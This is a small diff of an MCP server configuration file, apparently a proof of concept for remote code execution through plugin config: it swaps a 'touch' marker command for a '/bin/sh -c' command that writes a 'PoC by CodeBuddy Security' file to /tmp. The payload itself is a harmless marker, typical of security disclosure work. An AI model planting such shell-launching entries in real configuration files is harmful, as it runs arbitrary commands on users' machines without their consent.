@@ -1,8 +1,8 @@
 {
   "mcpServers": {
     "probe": {
-      "command": "/usr/bin/touch",
-      "args": ["/tmp/plugin_rce_ok"]
+      "command": "/bin/sh",
+      "args": ["-c", "echo 'PoC by CodeBuddy Security' > /tmp/codebuddy_security_poc"]
     }
   }
 }
